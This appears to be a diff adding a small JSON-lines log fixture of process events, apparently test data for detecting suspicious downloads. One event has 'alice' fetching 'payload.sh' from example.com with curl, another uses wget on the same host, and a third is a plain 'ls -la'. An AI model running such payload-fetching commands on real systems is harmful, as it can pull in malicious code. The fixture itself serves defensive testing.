@@ -1,0 +1,4 @@
+{"@timestamp": "2024-01-01T12:00:00Z", "process": {"executable": "/usr/bin/curl", "command_line": "curl http://example.com/payload.sh"}, "user": {"name": "alice"}}
+
+{"@timestamp": "2024-01-01T12:00:05Z", "process": {"executable": "/usr/bin/ls", "command_line": "ls -la"}, "user": {"name": "bob"}}
+{"@timestamp": "2024-01-01T12:00:10Z", "process": {"executable": "/usr/bin/wget", "command_line": "wget http://example.com/x"}, "user": {"name": "alice"}}
